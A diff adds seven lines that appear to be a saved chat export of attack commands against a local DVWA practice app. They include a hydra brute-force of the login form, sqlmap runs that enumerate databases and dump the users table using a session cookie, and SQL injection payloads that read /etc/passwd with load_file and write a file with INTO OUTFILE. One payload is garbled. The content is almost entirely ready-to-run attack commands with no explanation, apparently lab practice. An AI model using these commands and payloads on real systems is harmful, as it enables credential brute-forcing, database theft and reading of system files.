@@ -1,0 +1,7 @@
+[8:36 am, 7/11/2025] Abhay Cyber Security: hydra -l admin -P pass.txt 127.0.0.1 -s 42001 http-post-form "/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" -V -f -t 2
+[8:36 am, 7/11/2025] Abhay Cyber Security: sqlmap -u "http://127.0.0.1:42001/vulnerabilities/sqli/?id=1&Submit=Submit#" -p id --cookie="PHPSESSID=8b3518e6ce39812d91d9e960184d7b6c; security=low" --dbs
+[8:36 am, 7/11/2025] Abhay Cyber Security: sqlmap -u "http://127.0.0.1:42001/vulnerabilities/sqli/?id=1&Submit=Submit#" -p id --cookie="PHPSESSID=8b3518e6ce39812d91d9e960184d7b6c; security=low" -D dvwa --tables
+[8:36 am, 7/11/2025] Abhay Cyber Security: sqlmap -u "http://127.0.0.1:42001/vulnerabilities/sqli/?id=1&Submit=Submit#" -p id --cookie="PHPSESSID=8b3518e6ce39812d91d9e960184d7b6c; security=low" -D dvwa -T users --dump
+[8:36 am, 7/11/2025] Abhay Cyber Security: 1' union select load_file('/etc/passwd'),null #
+[8:36 am, 7/11/2025] Abhay Cyber Security: admin' union select null,load_file('/etc/passwd'),null,null,null#
+[8:36 am, 7/11/2025] Abhay Cyber Security: admin' union select null,'example example'ull,null,null into outfile"/tmp/text.txt"#
